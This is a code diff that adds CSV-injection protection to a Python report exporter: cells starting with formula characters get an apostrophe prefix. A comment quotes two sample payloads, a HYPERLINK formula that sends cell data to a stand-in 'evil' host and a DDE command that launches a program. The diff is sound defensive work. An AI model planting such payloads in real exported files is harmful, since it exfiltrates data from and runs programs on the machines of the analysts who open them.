@@ -49,6 +49,28 @@ _COLUMNS = (
 
 _LIST_FIELDS = {"tags", "recommendations"}
 
+# A cell that starts with one of these is interpreted as a formula by
+# Excel, LibreOffice and Google Sheets (CWE-1236, "CSV injection"). Report
+# cells carry attacker-controlled log content, so e.g. a username of
+# `=HYPERLINK("http://evil/?"&A1,"x")` or `+cmd|' /C calc'!A0` would
+# execute (exfiltrate data, launch programs) when an analyst opens the
+# file. Tab and carriage return are included because some spreadsheet
+# apps strip them before evaluating the cell.
+_FORMULA_TRIGGERS = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _defang(value: object) -> object:
+    """Prefix text that could be read as a formula with `'` (OWASP's
+    recommended mitigation), forcing spreadsheets to treat it as text.
+
+    Only strings are touched: numeric columns (severity score,
+    confidence) stay numeric. The JSON export is deliberately left
+    unmodified - it is a data format that spreadsheets do not evaluate.
+    """
+    if isinstance(value, str) and value.startswith(_FORMULA_TRIGGERS):
+        return "'" + value
+    return value
+
 
 def render(report: AnalysisReport) -> str:
     """Render `report` as CSV text, ready to write to a file."""
@@ -62,5 +84,5 @@ def render(report: AnalysisReport) -> str:
             value = row.get(field)
             if isinstance(value, list):
                 row[field] = "; ".join(str(v) for v in value)
-        writer.writerow(row)
+        writer.writerow({column: _defang(cell) for column, cell in row.items()})
     return buffer.getvalue()
